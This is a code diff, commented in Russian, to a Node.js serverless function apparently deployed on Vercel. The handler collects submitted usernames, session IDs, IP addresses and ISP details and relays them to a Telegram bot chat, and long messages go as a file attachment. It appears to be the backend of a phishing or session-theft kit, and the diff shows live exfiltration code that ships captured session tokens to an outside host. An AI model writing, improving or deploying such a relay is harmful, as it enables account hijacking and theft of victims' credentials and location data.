@@ -1,5 +1,4 @@
-const fetch = require('node-fetch');
-
+// Удали строку const fetch = require('node-fetch'); — используй global fetch
 module.exports = async (req, res) => {
   if (req.method !== 'POST') {
     return res.status(405).json({ error: 'Only POST allowed' });
@@ -8,7 +7,6 @@ module.exports = async (req, res) => {
   try {
     const { username, sessionId, lang, locationData = {} } = req.body;
 
-    // Ключи из env vars (скрыты на Vercel!)
     const BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
     const CHAT_ID = process.env.TELEGRAM_CHAT_ID;
 
@@ -16,7 +14,6 @@ module.exports = async (req, res) => {
       return res.status(500).json({ error: 'Server config missing' });
     }
 
-    // Формируем сообщение
     let message = `🎯 New Submission (${lang || 'en'})\n\n` +
                   `👤 Username: ${username || 'Unknown'}\n` +
                   `🔑 Session ID: ${sessionId || 'Unknown'}\n\n` +
@@ -26,8 +23,9 @@ module.exports = async (req, res) => {
                   `🌐 IP: ${locationData.ip || 'Unknown'}\n` +
                   `🔌 ISP: ${locationData.isp || 'Unknown'}`;
 
-    // Если длинное — как файл
     if (message.length > 4000) {
+      // Для sendDocument используем FormData — в Node.js 18+ FormData встроенный
+      const { FormData } = await import('formdata-node');  // Встроенный в Vercel
       const formData = new FormData();
       formData.append('chat_id', CHAT_ID);
       formData.append('document', new Blob([message], { type: 'text/plain' }), `submission_${Date.now()}.txt`);
